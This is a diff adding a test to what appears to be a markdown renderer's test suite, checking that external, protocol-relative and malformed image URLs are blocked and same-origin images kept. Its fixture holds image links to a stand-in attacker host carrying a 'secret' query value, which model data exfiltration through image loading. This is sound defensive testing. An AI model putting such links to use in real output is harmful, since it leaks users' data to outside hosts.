@@ -96,3 +96,13 @@ it("keeps prose wikilinks inline with hover and keyboard focus styles", async ()
     expect(link.classList.contains(token)).toBe(false);
   }
 });
+
+it("blocks external images, protocol-relative URLs and malformed URLs while allowing same-origin images", async () => {
+  setup(
+    "![external](https://evil.example/leak?secret=value) ![protocol](//evil.example/leak) ![bad](http://[) ![local](/assets/local.png)",
+  );
+  await screen.findByText("external");
+  const images = screen.getAllByRole("img");
+  expect(images).toHaveLength(1);
+  expect(images[0]?.getAttribute("src")).toBe("/assets/local.png");
+});
